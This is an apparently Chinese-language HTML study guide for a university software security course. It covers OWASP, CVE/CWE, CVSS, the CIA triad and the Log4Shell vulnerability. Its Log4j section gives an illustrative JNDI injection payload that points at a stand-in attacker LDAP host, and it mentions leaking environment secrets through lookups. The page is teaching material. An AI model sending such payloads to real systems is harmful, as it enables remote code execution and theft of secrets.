@@ -1,0 +1,194 @@
+<!doctype html>
+<html lang="zh-CN"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>第2章 作业一辅导：安全标准、CVSS 与 CIA</title>
+<style>
+:root{
+  --ink:#1d2430; --muted:#5b6575; --line:#dfe3ea; --bg:#ffffff; --soft:#f5f7fb;
+  --accent:#1f5fbf; --accent-soft:#e8f0fc; --warn:#b45309; --warn-soft:#fdf3e3;
+  --ok:#15803d; --ok-soft:#e8f6ec; --red:#b91c1c; --red-soft:#fdecec;
+  --code-bg:#0f1623; --code-ink:#e6edf6;
+}
+@media (prefers-color-scheme: dark){
+  :root:not([data-theme="light"]){
+    --ink:#e6eaf0; --muted:#a3adbb; --line:#2c3442; --bg:#121722; --soft:#192030;
+    --accent:#7aa7ff; --accent-soft:#1b2a45; --warn:#f5b860; --warn-soft:#33270f;
+    --ok:#6fd08c; --ok-soft:#142b1c; --red:#ff8a8a; --red-soft:#3a1717;
+    --code-bg:#0a0e16; --code-ink:#e6edf6;
+  }
+}
+:root[data-theme="dark"]{
+  --ink:#e6eaf0; --muted:#a3adbb; --line:#2c3442; --bg:#121722; --soft:#192030;
+  --accent:#7aa7ff; --accent-soft:#1b2a45; --warn:#f5b860; --warn-soft:#33270f;
+  --ok:#6fd08c; --ok-soft:#142b1c; --red:#ff8a8a; --red-soft:#3a1717;
+}
+*{box-sizing:border-box}
+html{-webkit-text-size-adjust:100%}
+body{margin:0;background:var(--bg);color:var(--ink);
+  font-family:"Inter","Segoe UI","PingFang SC","Microsoft YaHei","WenQuanYi Zen Hei",system-ui,sans-serif;
+  font-size:15.5px;line-height:1.72}
+main{max-width:860px;margin:0 auto;padding:32px 16px 64px}
+header.cover{border-bottom:3px solid var(--accent);padding-bottom:18px;margin-bottom:26px}
+.kicker{font-size:12.5px;letter-spacing:.08em;text-transform:uppercase;color:var(--accent);font-weight:700}
+h1{font-size:30px;line-height:1.25;margin:6px 0 6px}
+.subtitle{color:var(--muted);font-size:15px;margin:0}
+.meta{display:flex;flex-wrap:wrap;gap:8px;margin-top:14px}
+.chip{font-size:12.5px;background:var(--soft);border:1px solid var(--line);border-radius:999px;padding:3px 11px;color:var(--muted)}
+.chip b{color:var(--ink);font-weight:600}
+h2{font-size:21px;margin:38px 0 12px;padding-left:12px;border-left:4px solid var(--accent);line-height:1.35;break-after:avoid}
+h3{font-size:17px;margin:24px 0 8px;break-after:avoid}
+h4{font-size:15.5px;margin:16px 0 6px;color:var(--accent);break-after:avoid}
+p{margin:8px 0}
+ul,ol{margin:6px 0 10px;padding-left:22px}
+li{margin:3px 0}
+a{color:var(--accent);word-break:break-all}
+.en{color:var(--muted);font-style:italic}
+.toc{background:var(--soft);border:1px solid var(--line);border-radius:10px;padding:14px 18px;margin:18px 0}
+.toc b{display:block;margin-bottom:4px}
+.toc ol{margin:0}
+.box{border-radius:10px;padding:12px 16px;margin:14px 0;border:1px solid var(--line);break-inside:avoid}
+.box .t{font-weight:700;font-size:13px;letter-spacing:.04em;margin-bottom:4px;display:block}
+.box.orig{background:var(--soft)} .box.orig .t{color:var(--muted)}
+.box.note{background:var(--accent-soft);border-color:transparent} .box.note .t{color:var(--accent)}
+.box.warn{background:var(--warn-soft);border-color:transparent} .box.warn .t{color:var(--warn)}
+.box.ok{background:var(--ok-soft);border-color:transparent} .box.ok .t{color:var(--ok)}
+.box.red{background:var(--red-soft);border-color:transparent} .box.red .t{color:var(--red)}
+.task{border:1px solid var(--line);border-left:5px solid var(--accent);border-radius:10px;padding:12px 16px 10px;margin:16px 0;break-inside:avoid}
+.task .tt{font-weight:700;font-size:16px;margin-bottom:4px}
+.task .tt span{display:inline-block;background:var(--accent);color:#fff;border-radius:6px;font-size:12px;padding:1px 8px;margin-right:8px;vertical-align:2px}
+.table-wrap{overflow-x:auto;margin:12px 0}
+table{border-collapse:collapse;width:100%;font-size:14px;break-inside:auto}
+th,td{border:1px solid var(--line);padding:7px 10px;vertical-align:top;text-align:left}
+th{background:var(--soft);font-weight:700}
+tr{break-inside:avoid}
+code{font-family:"JetBrains Mono","Consolas","DejaVu Sans Mono",monospace;font-size:.9em;background:var(--soft);border:1px solid var(--line);border-radius:4px;padding:0 4px}
+pre{background:var(--code-bg);color:var(--code-ink);border-radius:10px;padding:14px 16px;overflow-x:auto;font-size:13px;line-height:1.55;break-inside:avoid}
+pre code{background:none;border:0;padding:0;color:inherit;font-size:inherit}
+.opt{list-style:none;padding-left:0}
+.opt li{border:1px solid var(--line);border-radius:8px;padding:6px 12px;margin:6px 0}
+.opt li.right{border-color:var(--ok);background:var(--ok-soft)}
+.grid2{display:grid;grid-template-columns:1fr 1fr;gap:12px}
+@media (max-width:640px){.grid2{grid-template-columns:1fr} h1{font-size:25px}}
+.card{border:1px solid var(--line);border-radius:10px;padding:10px 14px;background:var(--soft);break-inside:avoid}
+.card b{color:var(--accent)}
+footer{margin-top:44px;padding-top:12px;border-top:1px solid var(--line);color:var(--muted);font-size:12.5px}
+.nav{display:flex;justify-content:space-between;gap:10px;margin-top:10px}
+@page{size:A4;margin:16mm 15mm 18mm}
+@media print{
+  :root{--bg:#fff}
+  body{font-size:11pt;line-height:1.62}
+  main{max-width:none;padding:0}
+  .nav{display:none}
+  a{color:var(--accent);text-decoration:none}
+  h2{margin-top:26px}
+}
+</style></head>
+<body><main>
+<header class="cover">
+  <div class="kicker">Software Security · Exercises · WS 2026/27 · 第 2 章</div>
+  <h1>作业一辅导：安全标准、CVSS 与 CIA</h1>
+  <p class="subtitle">Recap · Supporting Homework I — 注册与教室通知；OWASP / ASVS / CVE / CWE；CVSS；CIA 三元组</p>
+  <div class="meta">
+    <span class="chip">课次 <b>2026-10-21</b></span>
+    <span class="chip">BTU Cottbus-Senftenberg</span>
+    <span class="chip">Prof. Dr. Leen Lambers · Dr. Jens Kosiol</span>
+  </div>
+</header>
+<nav class="toc"><b>本章目录</b><ol><li>课程通知</li><li>下周练习课的展示方式</li><li>作业一任务回顾</li><li>软件安全标准与资源</li><li>通用漏洞评分系统 CVSS</li><li>CIA 三元组</li><li>讲解：作业一要点（CWE 对比与 Log4Shell）</li></ol></nav>
+
+<h2>1. 课程通知</h2>
+<div class="box red"><span class="t">⚠ 正式课程注册</span>
+<ul><li>必须在 <b>25.10.2026</b> 前在 “Informationsportal Lehre” 正式注册本课程。</li>
+<li>未注册者不能参加课程，也不能参加期末考试。</li>
+<li>可以在考试前一周之前退出考试。</li></ul></div>
+<div class="box warn"><span class="t">教室变更</span>
+<ul><li>所有线下练习课在 <b>LG1A/304</b>。</li>
+<li>第一次线下课：28.10.，9:15–10:45。</li>
+<li>其余线下课：25.11.、9.12.、13.1.、20.1.，这四次为 <b>9:00–11:15</b>。</li></ul></div>
+
+<h2>2. 下周练习课的展示方式</h2>
+<ul>
+<li>作业每道题由若干小组展示解答。</li>
+<li>大家一起讨论：正确性、清晰度、不同解答的异同。</li>
+<li>整个学期中，<b>每人至少展示一次</b>（作业或项目），并积极参与讨论。</li>
+</ul>
+<div class="box note"><span class="t">Be prepared to present your solution!</span>请做好展示准备。</div>
+
+<h2>3. 作业一任务回顾</h2>
+<p>任务与交付要求同第 1 章（CWE；Log4j + CIA；运行 Damn Vulnerable RESTaurant；每个 Task 四节结构；截止 27.10.）。</p>
+
+<h2>4. 软件安全标准与资源</h2>
+<div class="table-wrap"><table>
+<tr><th>名称</th><th>是什么</th><th>链接</th></tr>
+<tr><td><b>OWASP</b><br>Open Web Application Security Project</td><td>非营利组织，通过教育资源、开源软件和开源项目推动软件安全</td><td><a href="https://owasp.org">owasp.org</a></td></tr>
+<tr><td><b>OWASP ASVS</b><br>Application Security Verification Standard</td><td>开放的 Web 应用安全验证标准；提供一套高层的需求 / 测试，供架构师、开发、测试、安全人员、工具厂商和用户定义、构建、测试和验证安全应用</td><td><a href="https://owasp.org/projects/asvs">owasp.org/projects/asvs</a></td></tr>
+<tr><td><b>CVE</b><br>Common Vulnerabilities and Exposures</td><td>识别、定义并编目<b>已公开披露的具体漏洞</b></td><td><a href="https://www.cve.org/">cve.org</a></td></tr>
+<tr><td><b>CWE</b><br>Common Weakness Enumeration</td><td>社区维护的软件与硬件<b>弱点类型</b>列表</td><td><a href="https://cwe.mitre.org">cwe.mitre.org</a></td></tr>
+</table></div>
+
+<h2>5. 通用漏洞评分系统 <span class="en">CVSS</span></h2>
+<p>CVSS 用于刻画漏洞的主要特征，并给出反映其<b>严重程度</b>的数值分数。该分数可以转换成定性等级（low、medium、high、critical），帮助组织评估并排序漏洞管理工作。课件以 Log4j 零日漏洞的 GovCERT.ch 报告为例。</p>
+<p>链接：<a href="https://www.first.org/cvss/">first.org/cvss</a> · <a href="https://www.govcert.ch/blog/zero-day-exploit-targeting-popular-java-library-log4j/">GovCERT.ch：Log4j 零日漏洞</a></p>
+<div class="box note"><span class="t">讲解：分数与等级对照（CVSS v3.x / v4.0）</span>
+<div class="table-wrap"><table>
+<tr><th>分数</th><th>0.0</th><th>0.1–3.9</th><th>4.0–6.9</th><th>7.0–8.9</th><th>9.0–10.0</th></tr>
+<tr><td>等级</td><td>None</td><td>Low</td><td>Medium</td><td>High</td><td>Critical</td></tr>
+</table></div></div>
+
+<h2>6. CIA 三元组 <span class="en">CIA triad</span></h2>
+<div class="grid2">
+<div class="card"><b>Confidentiality 机密性</b><br>信息只被授权者读取。破坏例子：数据泄露、窃取密钥。</div>
+<div class="card"><b>Integrity 完整性</b><br>数据和系统只被授权者以授权方式修改。破坏例子：篡改数据、植入恶意代码。</div>
+<div class="card"><b>Availability 可用性</b><br>授权用户在需要时能够使用系统。破坏例子：DoS、系统崩溃。</div>
+</div>
+<p class="en">来源：[Payer21]，Software security | II. Software and system security principles</p>
+
+<h2>7. 讲解：作业一要点</h2>
+<div class="box note"><span class="t">说明</span>以下为整理时补充的参考要点，便于写报告。请自行核对来源并在 References 中注明。</div>
+
+<h3>7.1 CWE、CVE 与 OWASP Top 10 的区别</h3>
+<div class="table-wrap"><table>
+<tr><th></th><th>CWE</th><th>CVE</th><th>OWASP Top 10</th></tr>
+<tr><td>描述对象</td><td>弱点<b>类型</b>（代码 / 设计中的错误模式）</td><td>某个产品某个版本中的<b>具体漏洞实例</b></td><td>最关键的 Web 风险<b>类别</b></td></tr>
+<tr><td>粒度</td><td>细，有层级（Pillar → Class → Base → Variant）</td><td>最细，一个编号对应一个漏洞</td><td>粗，10 个大类，每类包含多个 CWE</td></tr>
+<tr><td>例子</td><td>CWE-79 跨站脚本</td><td>CVE-2021-44228（Log4Shell）</td><td>A05:2025 Injection</td></tr>
+<tr><td>目的</td><td>统一术语，便于预防、工具检测</td><td>统一识别和追踪已公开漏洞</td><td>提升开发者意识（不是标准）</td></tr>
+<tr><td>维护</td><td>MITRE</td><td>MITRE / CVE 计划</td><td>OWASP 社区</td></tr>
+</table></div>
+<p><b>关系：</b>一个 CVE 通常会映射到一个或多个 CWE（“它是哪类错误”），而 OWASP Top 10 的每个类别又聚合了多个 CWE。</p>
+<h4>一个 CWE 条目通常包含的信息</h4>
+<ul>
+<li>ID、名称、抽象层级（Pillar / Class / Base / Variant）与状态</li>
+<li>Description / Extended Description（描述）</li>
+<li>Relationships（父子与相关 CWE、所属视图和类别）</li>
+<li>Modes of Introduction（在哪个开发阶段引入）、Applicable Platforms（语言、技术）</li>
+<li>Common Consequences（影响的 CIA 维度与后果）、Likelihood of Exploit</li>
+<li>Demonstrative Examples（示例代码）、Observed Examples（相关 CVE）</li>
+<li>Potential Mitigations（缓解措施，按阶段）、Detection Methods</li>
+<li>References、Taxonomy Mappings 等</li>
+</ul>
+
+<h3>7.2 Log4j 漏洞（Log4Shell）</h3>
+<p>Apache Log4j 2 是广泛使用的 Java 日志库。它会在日志消息中解析 <code>${...}</code> 查找表达式，其中 JNDI lookup 可以访问外部 LDAP / RMI 服务器。攻击者只需让应用记录一条可控字符串（如 HTTP Header、用户名），即可让服务器加载并执行远程代码。</p>
+<pre><code># 攻击载荷示意（仅用于理解原理）
+User-Agent: ${jndi:ldap://attacker.example/a}
+# 被记录 → Log4j 解析 lookup → 连接攻击者 LDAP → 加载远程 Java 类 → RCE</code></pre>
+<div class="table-wrap"><table>
+<tr><th>CVE</th><th>内容</th><th>CVSS</th></tr>
+<tr><td>CVE-2021-44228</td><td>Log4Shell：JNDI lookup 导致远程代码执行（2.0-beta9 至 2.14.1）</td><td>10.0</td></tr>
+<tr><td>CVE-2021-45046</td><td>2.15.0 修复不完整，特定配置下仍可利用</td><td>9.0</td></tr>
+<tr><td>CVE-2021-45105</td><td>自引用 lookup 无限递归导致 DoS（2.16.0 修复不足）</td><td>5.9</td></tr>
+<tr><td>CVE-2021-44832</td><td>攻击者能修改配置时，经 JDBC Appender 实现 RCE</td><td>6.6</td></tr>
+</table></div>
+<p><b>相关 CWE</b>（NVD 对 CVE-2021-44228 的映射）：CWE-20 输入验证不当、CWE-400 资源消耗失控、CWE-502 不可信数据反序列化、CWE-917 表达式语言注入。</p>
+<h4>CIA 影响分析</h4>
+<div class="table-wrap"><table>
+<tr><th>维度</th><th>影响</th></tr>
+<tr><td>Confidentiality</td><td>高：RCE 后可读取任意数据；即使不执行代码，也可通过 <code>${env:...}</code> 等 lookup 把环境变量、密钥外泄到 DNS / LDAP</td></tr>
+<tr><td>Integrity</td><td>高：可篡改数据、安装后门、勒索软件或挖矿程序，并横向移动</td></tr>
+<tr><td>Availability</td><td>高：可关闭或加密系统；CVE-2021-45105 可直接造成 DoS</td></tr>
+</table></div>
+<p><b>缓解：</b>升级到 Log4j 2.17.1 及以上（Java 8）；临时措施为移除 <code>JndiLookup</code> 类；出站流量过滤；WAF 规则只能作为补充。</p>
+
+<footer>根据 SW-SEC-2627-Ex-02 课件整理。<span class="box-inline">标注“讲解/提示”的内容是整理时补充的说明，不属于原课件，请以课件与老师说明为准。</span><div class="nav"><a href="第01章_课程介绍与作业一.html">← 第1章</a><a href="第03章_作业二.html">第3章 →</a></div></footer>
+</main></body></html>
